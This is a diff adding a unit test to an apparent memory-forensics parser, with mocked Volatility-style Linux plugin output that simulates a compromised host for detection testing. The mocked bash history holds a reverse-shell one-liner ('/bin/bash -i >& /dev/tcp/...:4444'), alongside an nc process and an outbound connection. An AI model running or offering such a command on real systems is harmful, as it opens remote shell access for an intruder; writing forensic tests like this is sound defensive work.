@@ -75,3 +75,27 @@ def test_parse_memory(mock_run, tmp_path):
     netscan_art = [a for a in artifacts if a.source_type == "MEM_NETSCAN"][0]
     assert "10.0.0.99" in netscan_art.details
     assert netscan_art.ioc_detected == "10.0.0.99"
+
+
+@patch("src.parsers.mem_parser.subprocess.run")
+def test_parse_memory_linux_fallback(mock_run, tmp_path):
+    def side_effect(*args, **kwargs):
+        mock_result = MagicMock()
+        mock_result.returncode = 0
+        cmd = args[0]
+        if "linux.pslist" in cmd:
+            mock_result.stdout = json.dumps([{"PID": 222, "UID": 0, "COMM": "nc"}])
+        elif "linux.bash" in cmd:
+            mock_result.stdout = json.dumps([{"Process": "bash", "Command": "/bin/bash -i >& /dev/tcp/10.0.0.8/4444"}])
+        elif "linux.sockstat" in cmd:
+            mock_result.stdout = json.dumps([{"Proto": "TCP", "DstAddr": "185.220.101.1", "DstPort": 4444}])
+        else:
+            mock_result.stdout = "[]"
+        return mock_result
+
+    mock_run.side_effect = side_effect
+    dummy_file = tmp_path / "linux.mem"
+    dummy_file.write_text("elf")
+    arts = parse_memory(str(dummy_file))
+    assert [a.source_type for a in arts] == ["MEM_LINUX_PSLIST", "MEM_LINUX_BASH", "MEM_LINUX_SOCKSTAT"]
+    assert arts[2].ioc_detected == "185.220.101.1"
